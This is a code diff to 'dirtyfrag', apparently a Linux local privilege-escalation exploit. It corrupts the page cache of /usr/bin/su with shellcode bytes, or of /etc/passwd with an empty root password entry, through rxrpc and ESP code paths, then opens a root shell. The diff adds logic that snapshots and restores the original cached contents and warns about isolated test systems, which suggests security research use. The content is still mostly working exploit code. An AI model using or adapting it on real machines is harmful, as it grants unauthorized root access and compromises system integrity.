@@ -1693,6 +1693,165 @@ static const uint8_t su_marker[8] = {
 	0x31, 0xff, 0x31, 0xf6, 0x31, 0xc0, 0xb0, 0x6a,
 };
 
+#define CACHE_SNAPSHOT_MAX 4096
+
+struct cache_snapshot {
+	const char *path;
+	uint8_t before[CACHE_SNAPSHOT_MAX];
+	size_t len;
+	struct stat metadata;
+	int valid;
+	int needs_restore;
+};
+
+struct cache_restore_plan {
+	struct cache_snapshot su;
+	struct cache_snapshot passwd;
+};
+
+static int pread_exact_at(int fd, void *buf, size_t len, off_t offset)
+{
+	uint8_t *p = buf;
+	size_t done = 0;
+
+	while (done < len) {
+		ssize_t n = pread(fd, p + done, len - done, offset + (off_t)done);
+		if (n < 0 && errno == EINTR)
+			continue;
+		if (n <= 0)
+			return -1;
+		done += (size_t)n;
+	}
+	return 0;
+}
+
+static int capture_cache_snapshot(struct cache_snapshot *snapshot,
+		const char *path, size_t max_len)
+{
+	int fd = open(path, O_RDONLY | O_CLOEXEC);
+	if (fd < 0)
+		return -1;
+
+	struct stat st;
+	if (fstat(fd, &st) < 0 || st.st_size <= 0) {
+		close(fd);
+		return -1;
+	}
+
+	size_t len = (size_t)st.st_size;
+	if (len > max_len)
+		len = max_len;
+	if (pread_exact_at(fd, snapshot->before, len, 0) < 0) {
+		close(fd);
+		return -1;
+	}
+	close(fd);
+
+	snapshot->path = path;
+	snapshot->len = len;
+	snapshot->metadata = st;
+	snapshot->valid = 1;
+	return 0;
+}
+
+static int same_file_metadata(const struct stat *before,
+		const struct stat *after)
+{
+	return before->st_dev == after->st_dev &&
+		before->st_ino == after->st_ino &&
+		before->st_size == after->st_size &&
+		before->st_uid == after->st_uid &&
+		before->st_gid == after->st_gid &&
+		(before->st_mode & (S_IFMT | 07777)) ==
+			(after->st_mode & (S_IFMT | 07777));
+}
+
+static int restore_cache_snapshot(struct cache_snapshot *snapshot)
+{
+	if (!snapshot->needs_restore)
+		return 0;
+	if (!snapshot->valid)
+		return -1;
+
+	int last_advice_error = 0;
+	for (int attempt = 0; attempt < 3; attempt++) {
+		int fd = open(snapshot->path, O_RDONLY | O_CLOEXEC);
+		if (fd < 0)
+			continue;
+		last_advice_error = posix_fadvise(fd, 0, 0, POSIX_FADV_DONTNEED);
+		close(fd);
+
+		fd = open(snapshot->path, O_RDONLY | O_CLOEXEC);
+		if (fd < 0)
+			continue;
+		struct stat st;
+		uint8_t current[CACHE_SNAPSHOT_MAX];
+		int restored = fstat(fd, &st) == 0 &&
+			same_file_metadata(&snapshot->metadata, &st) &&
+			pread_exact_at(fd, current, snapshot->len, 0) == 0 &&
+			memcmp(current, snapshot->before, snapshot->len) == 0;
+		close(fd);
+
+		if (restored) {
+			snapshot->needs_restore = 0;
+			dprintf(STDERR_FILENO,
+					"dirtyfrag: page-cache restoration verified for %s\n",
+					snapshot->path);
+			return 0;
+		}
+	}
+
+	if (last_advice_error)
+		dprintf(STDERR_FILENO,
+				"dirtyfrag: POSIX_FADV_DONTNEED failed for %s: %s\n",
+				snapshot->path, strerror(last_advice_error));
+	dprintf(STDERR_FILENO,
+			"dirtyfrag: WARNING: page-cache restoration could not be verified for %s; reboot the isolated test system before reuse\n",
+			snapshot->path);
+	return -1;
+}
+
+static int restore_pending_targets(struct cache_restore_plan *plan)
+{
+	int failed = 0;
+	if (restore_cache_snapshot(&plan->su) < 0)
+		failed = 1;
+	if (restore_cache_snapshot(&plan->passwd) < 0)
+		failed = 1;
+	return failed ? -1 : 0;
+}
+
+static int prepare_restore_plan(struct cache_restore_plan *plan)
+{
+	const char *passwd_path = getenv("POC_TARGET_FILE");
+	if (!passwd_path || !*passwd_path)
+		passwd_path = "/etc/passwd";
+
+	memset(plan, 0, sizeof(*plan));
+	if (capture_cache_snapshot(&plan->su, TARGET_PATH, PAYLOAD_LEN) < 0 ||
+			capture_cache_snapshot(&plan->passwd, passwd_path,
+				CACHE_SNAPSHOT_MAX) < 0) {
+		dprintf(STDERR_FILENO,
+				"dirtyfrag: failed to capture restoration baseline\n");
+		return -1;
+	}
+
+	if (plan->su.len >= ENTRY_OFFSET + sizeof(su_marker) &&
+			memcmp(plan->su.before + ENTRY_OFFSET, su_marker,
+				sizeof(su_marker)) == 0) {
+		dprintf(STDERR_FILENO,
+				"dirtyfrag: /usr/bin/su already contains the exploit marker; clear the stale page cache before running again\n");
+		return -1;
+	}
+	if (plan->passwd.len >= 9 &&
+			memcmp(plan->passwd.before, "root::0:0", 9) == 0) {
+		dprintf(STDERR_FILENO,
+				"dirtyfrag: /etc/passwd already contains the exploit marker; clear the stale page cache before running again\n");
+		return -1;
+	}
+	return 0;
+}
+
 static int su_already_patched(void)
 {
 	int fd = open("/usr/bin/su", O_RDONLY);
@@ -1706,9 +1865,9 @@ static int su_already_patched(void)
 	return memcmp(got, su_marker, sizeof(su_marker)) == 0;
 }
 
-static int passwd_already_patched(void)
+static int passwd_already_patched(const char *path)
 {
-	int fd = open("/etc/passwd", O_RDONLY);
+	int fd = open(path, O_RDONLY);
 	if (fd < 0)
 		return 0;
 	char head[16];
@@ -1719,9 +1878,10 @@ static int passwd_already_patched(void)
 	return memcmp(head, "root::0:0", 9) == 0;
 }
 
-static int either_target_patched(void)
+static int either_target_patched(const struct cache_restore_plan *plan)
 {
-	return su_already_patched() || passwd_already_patched();
+	return su_already_patched() ||
+		passwd_already_patched(plan->passwd.path);
 }
 
 static void silence_stderr(int *saved_fd)
@@ -1892,6 +2052,53 @@ static int run_root_pty(void)
 	return 0;
 }
 
+static int run_rxrpc_corruption(int argc, char **argv)
+{
+	pid_t pid = fork();
+	if (pid < 0)
+		return 1;
+	if (pid == 0) {
+		int rc = rxrpc_lpe_main(argc, argv);
+		_exit(rc >= 0 && rc <= 255 ? rc : 1);
+	}
+
+	int status;
+	while (waitpid(pid, &status, 0) < 0) {
+		if (errno != EINTR)
+			return 1;
+	}
+	if (!WIFEXITED(status))
+		return 1;
+	return WEXITSTATUS(status);
+}
+
+static int attempt_esp(struct cache_restore_plan *plan,
+		int argc, char **argv)
+{
+	plan->su.needs_restore = 1;
+	return su_lpe_main(argc, argv);
+}
+
+static int attempt_rxrpc(struct cache_restore_plan *plan,
+		int argc, char **argv)
+{
+	plan->passwd.needs_restore = 1;
+	return run_rxrpc_corruption(argc, argv);
+}
+
+static int run_rxrpc_attempts(struct cache_restore_plan *plan,
+		int argc, char **argv)
+{
+	int rc = attempt_rxrpc(plan, argc, argv);
+	for (int i = 0;
+			!passwd_already_patched(plan->passwd.path) && i < 3; i++) {
+		if (restore_cache_snapshot(&plan->passwd) < 0)
+			return rc ? rc : 1;
+		rc = attempt_rxrpc(plan, argc, argv);
+	}
+	return rc;
+}
+
 int main(int argc, char **argv)
 {
 	int verbose = (getenv("DIRTYFRAG_VERBOSE") != NULL);
@@ -1900,6 +2107,7 @@ int main(int argc, char **argv)
 	int rc = 1;
 	int new_argc;
 	char **co_argv;
+	struct cache_restore_plan restore_plan;
 
 	for (int i = 1; i < argc; i++) {
 		if (!strcmp(argv[i], "--force-esp"))
@@ -1915,6 +2123,8 @@ int main(int argc, char **argv)
 		execlp("/bin/bash", "bash", (char *)NULL);
 		_exit(1);
 	}
+	if (prepare_restore_plan(&restore_plan) < 0)
+		return 1;
 
 	co_argv = append_corrupt_only(argc, argv, &new_argc);
 
@@ -1922,30 +2132,34 @@ int main(int argc, char **argv)
 		silence_stderr(&saved_err);
 
 	if (force_rxrpc) {
-		rc = rxrpc_lpe_main(new_argc, co_argv);
-		for (int i = 0; !passwd_already_patched() && i < 3; i++)
-			rc = rxrpc_lpe_main(new_argc, co_argv);
+		rc = run_rxrpc_attempts(&restore_plan, new_argc, co_argv);
 	} else if (force_esp) {
-		rc = su_lpe_main(new_argc, co_argv);
+		rc = attempt_esp(&restore_plan, new_argc, co_argv);
 	} else {
-		rc = su_lpe_main(new_argc, co_argv);
+		rc = attempt_esp(&restore_plan, new_argc, co_argv);
 		if (!su_already_patched()) {
-			rc = rxrpc_lpe_main(new_argc, co_argv);
-			for (int i = 0; !passwd_already_patched() && i < 3; i++)
-				rc = rxrpc_lpe_main(new_argc, co_argv);
+			if (restore_cache_snapshot(&restore_plan.su) < 0)
+				rc = 1;
+			else
+				rc = run_rxrpc_attempts(&restore_plan,
+						new_argc, co_argv);
 		}
 	}
 
-	int patched = either_target_patched();
+	int patched = either_target_patched(&restore_plan);
 
 	if (!verbose)
 		restore_stderr(saved_err);
 
 	if (patched) {
-		(void)run_root_pty();
-		return 0;
+		int session_rc = run_root_pty();
+		if (restore_pending_targets(&restore_plan) < 0)
+			return 7;
+		return session_rc == 0 ? 0 : 1;
 	}
 
+	if (restore_pending_targets(&restore_plan) < 0)
+		return 7;
 	dprintf(2, "dirtyfrag: failed (rc=%d)\n", rc);
 	return rc ? rc : 1;
 }
